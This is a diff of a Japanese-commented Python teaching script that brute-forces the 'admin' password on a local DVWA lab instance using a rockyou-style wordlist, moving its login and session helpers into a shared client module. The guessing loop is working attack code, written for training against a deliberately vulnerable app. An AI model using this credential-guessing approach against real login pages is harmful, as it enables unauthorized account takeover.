@@ -1,8 +1,13 @@
 """
-DVWA Brute Force (Low) の総当たり攻撃デモ。
+Stage 1: DVWA Brute Force (Low) の総当たり攻撃デモ。
 
 標準ライブラリのみで書かれているので、Dockerの公式pythonイメージで
 そのまま実行できます(pip installなど追加のセットアップは不要)。
+
+ターゲットのユーザーIDは `admin` に固定しています。ブルートフォース攻撃は
+一般的に「ユーザーIDは固定し、パスワードだけを総当たりする」形で行われます。
+`admin` は多くのシステムに存在しがちな、最も価値の高い(=最初に狙われる)
+デフォルトの管理者アカウント名だからです。
 
 ワードリストには rockyou.txt (実際の漏洩パスワードから作られた、
 ペネトレーションテストで世界的に使われる定番辞書)風のサンプルを使用します。
@@ -14,17 +19,18 @@ DVWA Brute Force (Low) の総当たり攻撃デモ。
 
     python brute_force.py /path/to/rockyou.txt
 
+「ユーザーIDそのものも本当は分からないはずでは?」という続きの疑問には
+enumerate_and_spray.py (Stage 2) で答えます。
+
 実行方法は handson/README.md を参照してください。
 """
 
-import http.cookiejar
-import re
 import sys
 import time
 import urllib.error
-import urllib.parse
-import urllib.request
 from pathlib import Path
+
+from dvwa_client import DvwaClient
 
 BASE_URL = "http://host.docker.internal:4280"
 TARGET_USER = "admin"
@@ -35,71 +41,25 @@ def load_wordlist(path):
     lines = Path(path).read_text(encoding="utf-8", errors="ignore").splitlines()
     return [line for line in lines if line and not line.startswith("#")]
 
-cookie_jar = http.cookiejar.CookieJar()
-opener = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(cookie_jar))
-
-TOKEN_RE = re.compile(r"name='user_token' value='([0-9a-f]+)'")
-
-
-def fetch_login_token():
-    with opener.open(f"{BASE_URL}/login.php") as res:
-        body = res.read().decode()
-    match = TOKEN_RE.search(body)
-    if not match:
-        raise RuntimeError("CSRFトークンが取得できませんでした。DVWAが起動しているか確認してください。")
-    return match.group(1)
-
-
-def login(username, password):
-    token = fetch_login_token()
-    data = urllib.parse.urlencode(
-        {
-            "username": username,
-            "password": password,
-            "Login": "Login",
-            "user_token": token,
-        }
-    ).encode()
-    opener.open(f"{BASE_URL}/login.php", data=data)
-
-
-def set_security_level_low():
-    # このスクリプト用のセッションは、ブラウザで設定したSecurity Levelとは別物なので、
-    # ここでも明示的に Low に設定する(未設定だとデフォルトの Impossible のまま)。
-    with opener.open(f"{BASE_URL}/security.php") as res:
-        body = res.read().decode()
-    token = TOKEN_RE.search(body).group(1)
-    data = urllib.parse.urlencode(
-        {"security": "low", "seclev_submit": "Submit", "user_token": token}
-    ).encode()
-    opener.open(f"{BASE_URL}/security.php", data=data)
-
-
-def try_password(username, password):
-    query = urllib.parse.urlencode(
-        {"username": username, "password": password, "Login": "Login"}
-    )
-    with opener.open(f"{BASE_URL}/vulnerabilities/brute/index.php?{query}") as res:
-        body = res.read().decode()
-    return "incorrect" not in body
-
 
 def main():
     wordlist_path = sys.argv[1] if len(sys.argv) > 1 else DEFAULT_WORDLIST_PATH
     wordlist = load_wordlist(wordlist_path)
     print(f"[*] ワードリスト: {wordlist_path} ({len(wordlist)}件)")
 
+    client = DvwaClient(BASE_URL)
+
     print("[*] admin/password でログインし、セッションを確立します...")
-    login("admin", "password")
+    client.login("admin", "password")
 
     print("[*] このスクリプトのセッションを Security Level: Low に設定します...")
-    set_security_level_low()
+    client.set_security_level("low")
 
     print(f"[*] ユーザー '{TARGET_USER}' のパスワードを総当たりで探索します...")
     start = time.monotonic()
     for i, candidate in enumerate(wordlist, start=1):
         print(f"    [{i}/{len(wordlist)}] 試行中: {candidate}")
-        if try_password(TARGET_USER, candidate):
+        if client.try_brute_login(TARGET_USER, candidate):
             elapsed = time.monotonic() - start
             print(f"[+] 発見: {candidate} ({i}回の試行, {elapsed:.1f}秒)")
             break
